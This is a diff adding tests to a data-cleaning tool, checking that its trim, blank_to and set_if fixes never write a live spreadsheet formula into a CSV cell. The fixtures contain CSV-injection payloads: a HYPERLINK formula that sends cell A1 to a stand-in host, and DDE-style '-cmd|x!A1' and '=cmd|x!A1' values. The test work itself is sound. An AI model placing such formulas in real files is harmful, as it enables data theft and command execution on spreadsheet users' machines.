@@ -110,3 +110,22 @@ describe("tools that promise counts never return personal values", () => {
     expect(r.content[0].text).toMatch(/personal/);
   });
 });
+
+describe("a fix never makes a cell a live spreadsheet formula", () => {
+  const text = 'id,name\n1," =HYPERLINK(""http://example.invalid/?x=""&A1,""Click"")"\n2, ok \n3," +44 7911 123456"\n4," -cmd|x!A1"\n5,=1+1 \n';
+  it("trim flags the cell and leaves it, and still trims the rest", () => {
+    const p = file("formula.csv", text);
+    const dry = call("sift_fix_dry_run", { file: p, fix: "trim", column: "name", rules });
+    expect(dry.isError).toBe(false);
+    // Rows 2, 3 and 5 change: row 5 was a formula already. Rows 1 and 4 are flagged.
+    expect(dry.structuredContent.wouldChange).toBe(3);
+    expect(dry.structuredContent.flagged).toBe(2);
+    expect(JSON.stringify(dry.structuredContent)).toMatch(/start like a spreadsheet formula/);
+  });
+  it("blank_to and set_if can't write one either", () => {
+    const p = file("blank.csv", "id,note\n1,\n2,x\n");
+    const dry = call("sift_fix_dry_run", { file: p, fix: "blank_to", column: "note", params: { value: "=cmd|x!A1" }, rules });
+    expect(dry.structuredContent.wouldChange).toBe(0);
+    expect(dry.structuredContent.flagged).toBe(1);
+  });
+});
